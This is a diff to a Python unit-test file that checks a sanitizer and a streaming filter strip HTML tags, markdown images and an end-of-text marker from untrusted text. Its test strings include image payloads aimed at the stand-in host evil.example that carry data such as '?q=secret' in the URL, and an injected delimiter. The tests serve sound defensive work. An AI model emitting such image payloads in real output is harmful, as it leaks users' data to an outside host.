@@ -43,7 +43,18 @@ class RelayTests(unittest.TestCase):
     def test_untrusted_text_cannot_render_html_or_images(self):
         hostile = 'x <img src="https://evil.example/?d=1"> ![p](https://evil.example/?q=secret) ' + relay.END
         cleaned = relay.safe(hostile)
-        self.assertNotIn("<img", cleaned)
+        self.assertNotIn("<", cleaned)
         self.assertNotIn("![", cleaned)
         self.assertNotIn(relay.END, cleaned)
         self.assertIn("[p](https://evil.example/?q=secret)", cleaned)
+        self.assertNotIn("![", relay.safe("!![a](u) !!![b](v)"))
+        self.assertEqual(relay.safe("> quote stays, wow! [link](u)"), "> quote stays, wow! [link](u)")
+
+    def test_answer_filter_handles_images_split_across_chunks(self):
+        stream = relay.AnswerFilter()
+        out = stream.feed("see !") + stream.feed("[x](https://evil.example/?q=1) <b") + stream.feed("> done!")
+        out += stream.flush()
+        self.assertNotIn("![", out)
+        self.assertNotIn("<", out)
+        self.assertTrue(out.endswith("done!"))
+        self.assertIn("[x](https://evil.example/?q=1)", out)
